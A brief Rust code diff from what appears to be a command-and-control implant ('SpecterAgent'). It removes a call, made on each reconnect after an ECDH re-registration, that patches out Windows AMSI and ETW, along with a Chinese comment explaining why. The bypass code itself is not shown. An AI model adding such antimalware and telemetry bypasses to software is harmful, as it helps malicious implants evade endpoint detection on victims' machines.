@@ -78,9 +78,6 @@ impl SpecterAgent {
 
             match self.ecdh_init_handshake().await {
                 Ok(()) => {
-                    // 每次重连都补一次 AMSI/ETW 补丁：宿主进程可能在离线期间
-                    // 被还原，补丁失败只记警告，不阻断主循环。
-                    self.apply_amsi_etw_bypass();
                     info!(
                         agent_id = format_args!("0x{:08X}", self.agent_id),
                         "re-registration complete — resuming main loop"
